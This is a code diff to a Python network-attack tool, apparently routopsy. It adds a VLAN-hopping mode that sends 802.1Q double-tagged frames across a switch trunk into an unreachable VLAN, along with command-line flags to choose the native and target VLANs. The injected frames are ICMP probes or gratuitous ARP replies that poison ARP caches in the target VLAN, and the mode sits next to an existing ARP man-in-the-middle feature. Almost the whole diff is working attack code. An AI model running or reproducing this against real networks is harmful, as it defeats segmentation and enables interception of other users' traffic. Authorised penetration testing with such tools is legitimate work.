@@ -353,6 +353,54 @@ def run_arp_mitm(interface, victim_ip, gateway_ip, duration, report_path=None):
         print(Fore.GREEN + Style.BRIGHT + '[+]Wrote network-visibility report to {}'.format(report_path))
 
 
+def run_vlan_hop(interface, native_vlan, target_vlan, target_ip, src_ip,
+                 arp_mac=None, count=5):
+    """802.1Q double-tag VLAN hop: inject a payload into a VLAN across a trunk.
+
+    Outer tag = the trunk's native VLAN (popped by the first switch), inner tag =
+    the target VLAN (delivered by the far switch). One-way: there is no tagged
+    return path, so this injects (an ICMP probe, or a gratuitous ARP to poison a
+    cross-VLAN cache) rather than establishing a session.
+    """
+    from routopsy.protocols import vlan
+
+    src_mac = utility.get_mac_address_from_interface(interface)
+    if not src_mac:
+        print(Fore.RED + Style.BRIGHT + '[!]Could not read a MAC for {}.'.format(interface))
+        sys.exit(1)
+    if not src_ip:
+        src_ip = utility.get_ip_address_from_interface(interface) or '0.0.0.0'
+
+    print(Fore.YELLOW + Style.BRIGHT +
+          '[!]VLAN double-tagging is one-way and breaks segmentation — only on '
+          'networks you are authorised to test.')
+    print(Fore.YELLOW + Style.BRIGHT +
+          '[-]Hopping: outer(native) VLAN {} -> inner(target) VLAN {} on {}'.format(
+              native_vlan, target_vlan, interface))
+    print(Fore.YELLOW + Style.BRIGHT +
+          '    Precondition: you must be on the trunk\'s native VLAN ({}) and VLAN '
+          '{} must be trunked to the target switch.'.format(native_vlan, target_vlan))
+
+    if arp_mac:
+        payload = vlan.gratuitous_arp(src_ip, arp_mac, target_ip)
+        kind = 'gratuitous ARP (claim {} is-at {})'.format(src_ip, arp_mac)
+    else:
+        if not target_ip:
+            print(Fore.RED + Style.BRIGHT +
+                  '[!]--vlan-target-ip is required for the ICMP probe (or pass '
+                  '--vlan-arp-mac to inject a gratuitous ARP instead).')
+            sys.exit(1)
+        payload = vlan.icmp_probe(src_ip, target_ip)
+        kind = 'ICMP echo {} -> {}'.format(src_ip, target_ip)
+
+    print(Fore.YELLOW + Style.BRIGHT + '[-]Injecting {} x {}'.format(count, kind))
+    vlan.hop(interface, src_mac, native_vlan, target_vlan, payload, count=count)
+    print(Fore.GREEN + Style.BRIGHT +
+          '[+]Sent {} double-tagged frame(s) into VLAN {}. One-way: confirm on a '
+          'host in the target VLAN (it has no tagged path to reply to you).'.format(
+              count, target_vlan))
+
+
 def run_vxlan_inject(interface, target, vni_spec, overlay, port, reach_ip,
                      poison_mac, listen, timeout):
     """Self-contained VXLAN overlay injection + FDB poisoning.
@@ -899,6 +947,13 @@ def cli():
     parser.add_argument('--arp-mitm', required=False, action='store_true', help='L2 attack (self-contained): ARP-poison a victim<->gateway path to become on-path, forward transparently, and feed the intercepted conversation into the network-visibility report (--report). Needs --interface and --arp-victim. Hold for --scan-timeout seconds (default 30); caches are restored on exit.')
     parser.add_argument('--arp-victim', required=False, metavar='IP', help='Victim IP to ARP-poison for --arp-mitm.')
     parser.add_argument('--arp-gateway', required=False, metavar='IP', help='The other endpoint to poison for --arp-mitm (defaults to the host default gateway).')
+    parser.add_argument('--vlan-hop', required=False, action='store_true', help='L2 attack (self-contained): 802.1Q double-tag VLAN hop. Inject a frame tagged outer=--vlan-native (the trunk native VLAN, popped by the first switch) + inner=--vlan-target into a VLAN you cannot reach. One-way. Needs --interface and --vlan-target; an ICMP probe (--vlan-target-ip) or a gratuitous ARP (--vlan-arp-mac).')
+    parser.add_argument('--vlan-native', required=False, type=int, metavar='ID', help='Outer 802.1Q tag for --vlan-hop = the trunk native VLAN (default 1). The first switch pops this.')
+    parser.add_argument('--vlan-target', required=False, type=int, metavar='ID', help='Inner 802.1Q tag for --vlan-hop = the VLAN to reach on the far switch.')
+    parser.add_argument('--vlan-target-ip', required=False, metavar='IP', help='Destination IP (in the target VLAN) for the ICMP probe, or the victim for the gratuitous ARP.')
+    parser.add_argument('--vlan-src-ip', required=False, metavar='IP', help='Source IP for the injected payload (use one in the target VLAN subnet). Defaults to the interface IP.')
+    parser.add_argument('--vlan-arp-mac', required=False, metavar='MAC', help='Inject a gratuitous ARP (claim --vlan-src-ip is-at this MAC) into the target VLAN instead of an ICMP probe — cross-VLAN ARP poisoning.')
+    parser.add_argument('--vlan-count', required=False, type=int, metavar='N', help='How many double-tagged frames to send for --vlan-hop (default 5).')
 
     args = parser.parse_args()
 
@@ -1009,6 +1064,20 @@ def cli():
         run_arp_mitm(args.interface, args.arp_victim, args.arp_gateway,
                      float(args.scan_timeout) if args.scan_timeout else 30.0,
                      args.report)
+        sys.exit(0)
+
+    # --vlan-hop is a self-contained L2 double-tagging injection. Handle and exit.
+    if args.vlan_hop:
+        if not args.interface or not utility.check_if_interface_exists(args.interface):
+            print('Please provide a valid --interface for --vlan-hop.')
+            sys.exit(1)
+        if args.vlan_target is None:
+            print('Please provide --vlan-target (the inner/destination VLAN) for --vlan-hop.')
+            sys.exit(1)
+        run_vlan_hop(args.interface,
+                     args.vlan_native if args.vlan_native is not None else 1,
+                     args.vlan_target, args.vlan_target_ip, args.vlan_src_ip,
+                     args.vlan_arp_mac, args.vlan_count if args.vlan_count else 5)
         sys.exit(0)
 
     # --crack is a self-contained mode: it does not need the scan/attack
